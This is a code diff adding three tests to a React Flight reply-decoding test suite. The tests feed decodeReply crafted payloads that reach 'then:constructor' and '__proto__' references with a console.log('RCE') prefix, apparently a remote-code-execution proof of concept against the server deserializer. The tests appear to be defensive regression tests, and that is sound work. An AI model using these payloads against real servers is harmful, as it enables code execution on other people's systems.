@@ -62,6 +62,46 @@ describe('ReactFlightDOMReply', () => {
     });
   }
 
+  it('malicious reply', async () => {
+    const b =
+      '{"0": "{"status":"resolved_model","reason":-1,"_response":{"_prefix":"console.log(\'RCE\')//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{"then":"$B"}"}",},{"1": "$@0"}';
+
+    const body = await ReactServerDOMClient.encodeReply(b);
+    const formData2 = await ReactServerDOMServer.decodeReply(
+      body,
+      webpackServerMap,
+    );
+  });
+
+  it('malicious reply2', async () => {
+    const body = new FormData();
+    body.set(
+      '0',
+      '{"status":"resolved_model","reason":-1,"_response":{"_prefix":"console.log(\'RCE\')//","_formData":{"get":"$1:then:constructor"}},"then":"$1:then","value":"{\\"then\\":\\"$B\\"}"}',
+    );
+    body.set('1', '"$@0"');
+
+    const result = await ReactServerDOMServer.decodeReply(
+      body,
+      webpackServerMap,
+    );
+
+    expect(result).toEqual({test: 'test'});
+  });
+
+  it('malicious reply3', async () => {
+    const body = new FormData();
+    body.set('0', '{"callback": "$1:__proto__:then"}');
+    body.set('1', '"$@0"');
+
+    const result = await ReactServerDOMServer.decodeReply(
+      body,
+      webpackServerMap,
+    );
+
+    expect(result).toEqual({test: 'test'});
+  });
+
   it('can pass undefined as a reply', async () => {
     const body = await ReactServerDOMClient.encodeReply(undefined);
     const missing = await ReactServerDOMServer.decodeReply(
